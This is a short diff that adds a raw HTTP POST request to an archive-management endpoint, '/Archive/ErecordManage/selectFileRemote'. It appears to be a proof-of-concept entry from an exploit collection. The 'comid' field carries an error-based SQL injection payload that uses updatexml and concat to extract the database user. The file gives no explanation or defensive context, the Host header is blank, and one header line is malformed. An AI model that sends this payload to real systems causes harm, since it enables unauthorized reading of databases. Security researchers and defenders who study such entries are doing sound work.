@@ -1,0 +1,10 @@
+POST /Archive/ErecordManage/selectFileRemote HTTP/1.1
+Host: 
+Accept: */* Accept-Encoding: gzip, deflate
+Accept-Encoding: gzip
+Connection: keep-alive
+Content-Length: 76
+Content-Type: application/x-www-form-urlencoded
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/[REDACTED] Safari/537.36
+
+userID=admin&fondsid=1&comid=' and updatexml(1,concat(0x7e,user(),0x7e),1)=1
